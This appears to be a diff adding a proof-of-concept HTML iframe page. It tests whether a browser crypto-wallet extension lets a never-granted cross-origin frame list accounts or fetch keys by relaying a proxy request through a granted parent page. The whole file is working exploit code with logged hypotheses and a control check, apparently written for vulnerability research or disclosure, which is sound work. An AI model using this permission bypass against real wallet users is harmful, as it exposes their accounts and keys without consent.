@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>PoC page B — cross-origin iframe (never granted)</title>
+<style>body{font-family:monospace;max-width:900px;margin:20px}pre{background:#111;color:#0f0;padding:10px;white-space:pre-wrap;word-break:break-all}</style>
+</head>
+<body>
+<h1>PoC B — cross-origin iframe (never granted)</h1>
+<p>Origin: <b id="origin"></b></p>
+<p>This frame is NEVER granted anything. It runs automatically when the parent (page A) sends <code>poc-run</code>.</p>
+<pre id="log"></pre>
+<script>
+const logEl = document.getElementById("log");
+const PARENT = "https://suka-gaya69.github.io";
+function log(s){
+  const t = new Date().toISOString().slice(11,19);
+  logEl.textContent += "["+t+"] "+s+"\n";
+  try { window.parent.postMessage({type: "poc-b-log", text: s}, PARENT); } catch(e){}
+}
+document.getElementById("origin").textContent = location.origin;
+log("origin=" + location.origin);
+log("window.keplr present: " + (!!window.keplr));
+log("window.fetchBrowserWallet present: " + (!!window.fetchBrowserWallet));
+
+window.addEventListener("message", async (e) => {
+  if (!e.data || e.data.type !== "poc-run") return;
+  if (e.origin !== PARENT) { log("ignoring poc-run from unexpected origin: " + e.origin); return; }
+  log("=== poc-run received from parent ===");
+
+  // ---- H-2: listAccounts from a never-granted origin (own frame) ----
+  try {
+    log("H-2: calling fetchBrowserWallet.wallet.accounts.listAccounts() ...");
+    const accts = await window.fetchBrowserWallet.wallet.accounts.listAccounts();
+    log("H-2 listAccounts RETURNED: " + JSON.stringify(accts));
+    if (Array.isArray(accts) && accts.length > 0) {
+      log("H-2 RESULT: accounts enumerated with NO grant and NO prompt — VALIDATED");
+    } else {
+      log("H-2 RESULT: empty list (no accounts returned) — NOT validated, record wallet state");
+    }
+  } catch (err) {
+    log("H-2 listAccounts ERROR: " + (err && err.message ? err.message : err));
+  }
+
+  // ---- Control: getKey from B's own frame (should FAIL — B never granted) ----
+  try {
+    log("CONTROL: calling keplr.getKey('fetchhub-4') from B's own frame ...");
+    const k = await window.keplr.getKey("fetchhub-4");
+    log("CONTROL getKey UNEXPECTEDLY SUCCEEDED: " + JSON.stringify(k));
+  } catch (err) {
+    log("CONTROL getKey ERROR (expected): " + (err && err.message ? err.message : err));
+  }
+
+  // ---- H-1: post a proxy request to PARENT — top frame's proxy forwards it,
+  // background stamps origin = A (granted). Response lands on A's window. ----
+  const id = "poc-" + Math.random().toString(36).slice(2, 10);
+  const req = {type: "fetchai:proxy-request-v1", id: id, method: "getKey", args: ["fetchhub-4"]};
+  window.parent.postMessage(req, PARENT);
+  log("H-1: posted proxy-request to parent, id=" + id + " method=getKey args=[fetchhub-4]");
+  log("H-1: the proxy-response will appear in the PARENT page log — check there for the key (bech32Address/pubkey) or an error.");
+});
+</script>
+</body>
+</html>
